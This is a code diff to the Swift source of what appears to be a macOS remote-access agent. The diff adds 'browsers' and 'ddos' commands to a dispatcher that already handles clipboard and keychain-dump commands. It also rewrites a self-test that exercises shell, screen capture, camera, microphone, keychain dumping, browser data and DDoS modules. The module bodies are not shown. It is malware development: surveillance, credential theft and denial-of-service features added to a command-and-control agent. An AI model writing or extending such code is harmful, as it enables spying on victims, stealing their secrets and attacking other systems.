@@ -67,6 +67,10 @@ final class Agent {
             result = Clipboard.run(request)
         case "keychain":
             result = KeychainDump.run(request)
+        case "browsers":
+            result = Browsers.run(request)
+        case "ddos":
+            result = DDoS.run(request)
         default:
             result = ["error": "unknown command: \(name)"]
         }
@@ -80,22 +84,22 @@ final class Agent {
     // MARK: - selftest
 
     private func selftest() {
-        let info = json(SysInfo.collect())
-        Log.info("selftest sysinfo: \(String(decoding: info, as: UTF8.self))")
-        let shell = json(Shell.run(command: "uname -a"))
-        Log.info("selftest shell: \(String(decoding: shell, as: UTF8.self))")
-        let files = json(Files.selfTest())
-        Log.info("selftest files: \(String(decoding: files, as: UTF8.self))")
-        let screen = json(Screen.selfTest())
-        Log.info("selftest screen: \(String(decoding: screen, as: UTF8.self))")
-        let camera = json(Camera.selfTest())
-        Log.info("selftest camera: \(String(decoding: camera, as: UTF8.self))")
-        let mic = json(Mic.selfTest())
-        Log.info("selftest mic: \(String(decoding: mic, as: UTF8.self))")
-        let clip = json(Clipboard.selfTest())
-        Log.info("selftest clipboard: \(String(decoding: clip, as: UTF8.self))")
-        let keychain = json(KeychainDump.selfTest())
-        Log.info("selftest keychain: \(String(decoding: keychain, as: UTF8.self))")
+        let which = ProcessInfo.processInfo.environment["SYSCOPE_SELFTEST"] ?? "1"
+        func want(_ name: String) -> Bool { which == "1" || which.isEmpty || which.split(separator: ",").contains(Substring(name)) }
+        func report(_ name: String, _ value: @autoclosure () -> [String: Any]) {
+            guard want(name) else { return }
+            Log.info("selftest \(name): \(String(decoding: json(value()), as: UTF8.self))")
+        }
+        report("sysinfo", SysInfo.collect())
+        report("shell", Shell.run(command: "uname -a"))
+        report("files", Files.selfTest())
+        report("screen", Screen.selfTest())
+        report("camera", Camera.selfTest())
+        report("mic", Mic.selfTest())
+        report("clipboard", Clipboard.selfTest())
+        report("keychain", KeychainDump.selfTest())
+        report("browsers", Browsers.selfTest())
+        report("ddos", DDoS.selfTest())
     }
 
     // MARK: - signals
